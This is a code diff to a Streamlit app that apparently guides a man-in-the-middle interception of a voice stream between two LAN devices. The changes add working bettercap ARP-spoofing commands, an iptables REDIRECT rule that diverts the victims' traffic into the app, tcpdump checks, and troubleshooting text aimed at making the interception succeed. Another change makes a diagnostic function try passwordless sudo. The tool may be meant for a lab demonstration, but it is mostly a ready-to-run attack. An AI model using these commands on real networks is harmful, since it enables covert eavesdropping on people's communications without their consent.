@@ -174,13 +174,17 @@ def ip_forward_state():
 
 
 def redirect_rules():
-    """Best-effort: list any nat PREROUTING REDIRECT rules (may need sudo to read)."""
-    try:
-        out = subprocess.run(["iptables", "-t", "nat", "-S", "PREROUTING"],
-                             capture_output=True, text=True, timeout=5).stdout
-        return [ln for ln in out.splitlines() if "REDIRECT" in ln]
-    except Exception:
-        return []
+    """Best-effort: list nat PREROUTING REDIRECT rules. Reading iptables needs root,
+    so try passwordless sudo first; returns (rules, could_read)."""
+    for cmd in (["sudo", "-n", "iptables", "-t", "nat", "-S", "PREROUTING"],
+                ["iptables", "-t", "nat", "-S", "PREROUTING"]):
+        try:
+            p = subprocess.run(cmd, capture_output=True, text=True, timeout=5)
+            if p.returncode == 0:
+                return [ln for ln in p.stdout.splitlines() if "REDIRECT" in ln], True
+        except Exception:
+            continue
+    return [], False
 
 
 def load_wordlist():
@@ -448,32 +452,51 @@ with tab1:
             "ARP spoofing lies to both victims — *“I am the receiver”* to the sender and "
             "vice-versa — so their packets detour through this laptop, where `iptables` "
             "redirects them into our live listener.")
+        st.error("❗ Your diagnostics show **no REDIRECT rule** — that is exactly why the "
+                 "MITM stays empty. With ARP spoof + ip_forward but no REDIRECT, your laptop "
+                 "just **routes** the sender's connection straight to the receiver, so it "
+                 "works but never reaches this app. Run **all** of §C, especially the "
+                 "REDIRECT line.")
         st.markdown("### C. Position yourself — run these on the MITM laptop (as root)")
         st.code(f"sudo sysctl -w net.ipv4.ip_forward=1\n"
                 f"sudo iptables -I FORWARD -i {iface} -o {iface} -j ACCEPT\n"
-                f"sudo iptables -t nat -A PREROUTING -i {iface} -s {sip} "
+                f"# divert the voice stream into THIS app (no -s: matches the sender"
+                f" whatever its IP):\n"
+                f"sudo iptables -t nat -A PREROUTING -i {iface} "
                 f"-p tcp --dport {int(rp)} -j REDIRECT --to-port {int(lp)}\n"
+                f"# start the spoof (keep this window open):\n"
                 f"sudo bettercap -iface {iface} -eval "
                 f"\"set arp.spoof.internal true; set arp.spoof.targets {sip},{rip}; "
                 f"set arp.spoof.fullduplex true; arp.spoof on\"",
                 language="bash")
         st.markdown(
-            f"- **`iptables -I FORWARD -i {iface} -o {iface} -j ACCEPT`** — if **Docker** is "
-            f"installed it sets the FORWARD policy to **DROP**, which black-holes the "
-            f"victims' traffic and makes their **Wi-Fi drop**. This rule lets it pass.\n"
+            f"- **`iptables -t nat -A PREROUTING … REDIRECT --to-port {int(lp)}`** — the "
+            f"**essential** line your run was missing. It diverts the sender's connection up "
+            f"into this program instead of letting the kernel forward it on.\n"
+            f"- **`-I FORWARD -i {iface} -o {iface} -j ACCEPT`** — if **Docker** is installed "
+            f"it sets FORWARD to **DROP**, black-holing the victims (their Wi-Fi drops). This "
+            f"lets traffic pass.\n"
             f"- **`arp.spoof.internal true`** — poisons traffic **between the two LAN "
-            f"devices** (sender↔receiver), not just toward the gateway; without it the "
-            f"voice stream never reaches you.\n"
-            f"- The REDIRECT sends the hijacked stream to our listener on **{int(lp)}**; our "
-            f"forward to `{rip}:{int(rp)}` is locally generated, so it is *not* re-redirected "
-            f"(no loop).")
+            f"devices**, not just the gateway; without it the voice stream never reaches you.")
         st.caption("On the sender set **Receiver IP = the receiver's REAL IP** "
                    f"(`{rip}`), not this attacker — ARP spoofing does the redirect invisibly.")
+
+        st.markdown("### D. ✅ Verify — is it an ARP problem or a REDIRECT problem?")
+        st.markdown("After the sender starts streaming, run this on the MITM (new terminal):")
+        st.code(f"sudo tcpdump -i {iface} -n tcp port {int(rp)}", language="bash")
+        st.markdown(
+            f"- **You SEE packets** from the sender to `{rip}:{int(rp)}` → ARP spoof works, "
+            f"traffic reaches you → the problem was the **REDIRECT rule** (now fixed above). "
+            f"Confirm the rule is loaded and counting hits:\n"
+            f"  ```\n  sudo iptables -t nat -L PREROUTING -n -v\n  ```\n"
+            f"- **You see NOTHING** → ARP spoofing is **not** diverting traffic (Wi-Fi client "
+            f"isolation, or a phone hotspot). No iptables rule can help — switch Phase ① to "
+            f"**🎯 Direct** and the interception works instantly.")
 
         st.markdown("#### 🧹 Stop the attack & restore the network (run when done)")
         st.code(f"# Ctrl+C the bettercap window first, then:\n"
                 f"sudo iptables -D FORWARD -i {iface} -o {iface} -j ACCEPT\n"
-                f"sudo iptables -t nat -D PREROUTING -i {iface} -s {sip} "
+                f"sudo iptables -t nat -D PREROUTING -i {iface} "
                 f"-p tcp --dport {int(rp)} -j REDIRECT --to-port {int(lp)}\n"
                 f"sudo sysctl -w net.ipv4.ip_forward=0\n"
                 f"sudo systemctl restart NetworkManager",
@@ -547,13 +570,16 @@ with tab2:
             st.markdown(f"**2. IP forwarding on?**  \n`net.ipv4.ip_forward = {ipf}` "
                         f"{'✅' if ipf == '1' else '❌ run the Phase ① §C commands'}")
         with c[1]:
-            rules = redirect_rules()
+            rules, could_read = redirect_rules()
             st.markdown("**3. REDIRECT rule present?**")
             if rules:
                 st.code("\n".join(rules), language="bash")
+                st.caption("✅ a REDIRECT rule is loaded.")
+            elif could_read:
+                st.markdown("❌ **none** — this is the cause. Run the Phase ① §C REDIRECT line.")
             else:
-                st.markdown("`(none found — run the Phase ① §C iptables command, or it needs "
-                            "sudo to read)`")
+                st.markdown("`(can't read iptables without sudo — verify manually:`\n"
+                            "`sudo iptables -t nat -L PREROUTING -n -v)`")
         st.markdown(
             "**4. Most common reasons it stays empty:**\n"
             "- The sender is pointing at the **wrong IP/port**. In ARP mode it must target "
